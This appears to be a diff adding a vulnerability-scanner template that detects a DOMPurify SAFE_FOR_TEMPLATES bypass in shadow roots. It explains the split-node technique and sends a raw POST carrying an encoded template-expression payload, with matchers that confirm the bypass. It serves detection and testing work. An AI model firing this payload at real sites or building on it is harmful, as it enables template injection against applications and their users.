@@ -1,0 +1,67 @@
+id: ghsa-cg2g-xh64-v4q7-harness
+
+info:
+  name: DOMPurify SAFE_FOR_TEMPLATES bypass in attached shadow root (GHSA-cg2g-xh64-v4q7)
+  author: oneday-lab
+  severity: low
+  description: |
+    DOMPurify 3.4.4 - 3.4.16 with SAFE_FOR_TEMPLATES:true and a DOM-returning
+    mode (IN_PLACE / RETURN_DOM / RETURN_DOM_FRAGMENT) sanitizes the text nodes
+    of an attached shadow root only per node. A template expression split across
+    two text nodes by a disallowed separator element (`$` <object> `{...}`)
+    re-forms once the separator is removed and is never re-examined: the
+    post-walk `_scrubTemplateExpressions` safety net normalizes and re-strips
+    the light DOM and <template>.content but never enters an attached shadow
+    root. The reconstituted expression is then evaluated by the application's
+    template engine.
+
+    The harness is a server-side component renderer that injects the `html`
+    request parameter into a shadow root, sanitizes the host node in place with
+    SAFE_FOR_TEMPLATES and serializes the result as declarative shadow DOM.
+    The same markup is placed in the light DOM as a control: the light-DOM
+    copy is scrubbed in every version, only the shadow copy survives.
+  reference:
+    - https://github.com/cure53/DOMPurify/security/advisories/GHSA-cg2g-xh64-v4q7
+    - https://github.com/cure53/DOMPurify/pull/1672
+    - https://github.com/cure53/DOMPurify/commit/a77a3e78b59f72fa4d1c83f22e121ad9cc7d3575
+  classification:
+    cvss-metrics: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N
+    cvss-score: 3.1
+    cve-id: CVE-2026-116804
+    cwe-id: CWE-79
+  tags: cve,oneday,library,dompurify,harness,ghsa-cg2g-xh64-v4q7
+
+http:
+  - raw:
+      - |
+        POST /render HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        html=%24%3Cobject%3E%7B7*7%7D
+
+    matchers-condition: and
+    matchers:
+      # The split template expression `${7*7}` re-formed inside the shadow root
+      # and came back out of the sanitizer intact.
+      - type: regex
+        name: split-expression-survives-in-shadow-root
+        part: body
+        regex:
+          - '\$\{7\*7\}'
+
+      # The response really is the shadow-root serialization of the app.
+      - type: word
+        name: shadow-root-serialized
+        part: body
+        words:
+          - '<template shadowrootmode="open">'
+
+      # Control: the identical markup in the light DOM is scrubbed, so
+      # SAFE_FOR_TEMPLATES is active and the bypass is shadow-root specific.
+      - type: regex
+        name: light-dom-control-scrubbed
+        part: body
+        negative: true
+        regex:
+          - 'light-control">[^<]*\$\{'
